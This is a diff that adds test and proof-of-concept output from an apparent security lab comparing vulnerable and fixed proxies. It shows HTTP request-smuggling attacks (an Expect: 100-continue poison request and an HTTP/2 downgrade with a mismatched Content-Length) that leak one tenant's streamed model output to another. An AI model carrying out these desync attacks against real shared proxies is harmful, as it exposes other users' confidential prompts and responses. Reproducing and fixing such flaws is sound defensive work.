@@ -1,0 +1,61 @@
+## go vet
+
+## go test
+?   	vertex-desync-lab/cmd/poc	[no test files]
+=== RUN   TestVulnDowngradeLeaksVictimResponse
+    h2downgrade_test.go:34: LEAK CONFIRMED (downgrade): attacker received victim marker "MARKER-TENANT-VICTIM-9035"
+--- PASS: TestVulnDowngradeLeaksVictimResponse (0.16s)
+=== RUN   TestFixedDowngradeDoesNotLeak
+    h2downgrade_test.go:67: NO LEAK (downgrade): fixed proxy delivered each response to its own requester
+--- PASS: TestFixedDowngradeDoesNotLeak (0.16s)
+=== RUN   TestVulnProxyLeaksVictimResponse
+    scenario_test.go:32: LEAK CONFIRMED: attacker received victim marker "MARKER-TENANT-VICTIM-9035"
+--- PASS: TestVulnProxyLeaksVictimResponse (0.78s)
+=== RUN   TestFixedProxyDoesNotLeak
+    scenario_test.go:64: NO LEAK: fixed proxy delivered each response to its own requester
+--- PASS: TestFixedProxyDoesNotLeak (1.56s)
+PASS
+ok  	vertex-desync-lab/internal/lab	2.651s
+?   	vertex-desync-lab/stack-matrix/cmd/backendd	[no test files]
+?   	vertex-desync-lab/stack-matrix/cmd/goproxy	[no test files]
+?   	vertex-desync-lab/stack-matrix/cmd/runscenario	[no test files]
+?   	vertex-desync-lab/stack-matrix/cmd/tap	[no test files]
+
+## poc runner
+=== VULNERABLE proxy (GCP-2025-059 model) ===
+backend=127.0.0.1:39749 proxy=127.0.0.1:33123
+[a] poison request (Expect: 100-continue, body withheld) -> attacker received: "HTTP/1.1 100 Continue |  | HTTP/1.1 408 Request Timeout | Content-Length: 0"
+[b] victim's own request -> victim received first marker line: (no marker line)
+[c] attacker's follow-up request -> attacker received first marker line: data: {"tenant":"VICTIM","seq":0,"marker":"MARKER-TENANT-VICTIM-9035","prompt_echo":"victim-confidential-prompt","text":"tok-0"}
+    victim marker = MARKER-TENANT-VICTIM-9035 ; attacker marker = MARKER-TENANT-ATTACKER-e38e
+    leak=true victimGotOwn=false attackerGotOwn=false
+
+=== FIXED proxy ===
+backend=127.0.0.1:38707 proxy=127.0.0.1:37149
+[a] poison request (Expect: 100-continue, body withheld) -> attacker received: "HTTP/1.1 100 Continue"
+[b] victim's own request -> victim received first marker line: data: {"tenant":"VICTIM","seq":0,"marker":"MARKER-TENANT-VICTIM-9035","prompt_echo":"victim-confidential-prompt","text":"tok-0"}
+[c] attacker's follow-up request -> attacker received first marker line: data: {"tenant":"ATTACKER","seq":0,"marker":"MARKER-TENANT-ATTACKER-e38e","prompt_echo":"attacker-prompt","text":"tok-0"}
+    victim marker = MARKER-TENANT-VICTIM-9035 ; attacker marker = MARKER-TENANT-ATTACKER-e38e
+    leak=false victimGotOwn=true attackerGotOwn=true
+
+=== VULNERABLE downgrade proxy (HTTP/2 -> HTTP/1.1) ===
+backend=127.0.0.1:46393 downgrade-proxy=127.0.0.1:33289
+[a] poison request (h2 stream, declared Content-Length < actual DATA, phantom request appended) -> attacker received: "h2 response :status 400\n{\"error\":\"invalid request body\"}"
+[b] victim's own request -> victim received first marker line: data: {"tenant":"ATTACKER","seq":0,"marker":"MARKER-TENANT-ATTACKER-e38e","prompt_echo":"phantom-request","text":"tok-0"}
+[c] attacker's follow-up request -> attacker received first marker line: data: {"tenant":"VICTIM","seq":0,"marker":"MARKER-TENANT-VICTIM-9035","prompt_echo":"victim-confidential-prompt","text":"tok-0"}
+    victim marker = MARKER-TENANT-VICTIM-9035 ; attacker marker = MARKER-TENANT-ATTACKER-e38e
+    leak=true victimGotOwn=false attackerGotOwn=false
+
+=== FIXED downgrade proxy ===
+backend=127.0.0.1:39809 downgrade-proxy=127.0.0.1:43969
+[a] poison request (h2 stream, declared Content-Length < actual DATA, phantom request appended) -> attacker received: "h2 response :status 400\n{\"error\":\"content-length does not match HTTP/2 stream body\"}"
+[b] victim's own request -> victim received first marker line: data: {"tenant":"VICTIM","seq":0,"marker":"MARKER-TENANT-VICTIM-9035","prompt_echo":"victim-confidential-prompt","text":"tok-0"}
+[c] attacker's follow-up request -> attacker received first marker line: data: {"tenant":"ATTACKER","seq":0,"marker":"MARKER-TENANT-ATTACKER-e38e","prompt_echo":"attacker-prompt","text":"tok-0"}
+    victim marker = MARKER-TENANT-VICTIM-9035 ; attacker marker = MARKER-TENANT-ATTACKER-e38e
+    leak=false victimGotOwn=true attackerGotOwn=true
+
+=== VERDICT ===
+vulnerable proxy (Expect):   LEAK CONFIRMED - attacker obtained the victim tenant's streamed inference output
+fixed proxy (Expect):        NO LEAK - each requester received only its own response
+vulnerable proxy (downgrade): LEAK CONFIRMED - attacker obtained the victim tenant's streamed inference output
+fixed proxy (downgrade):      NO LEAK - each requester received only its own response
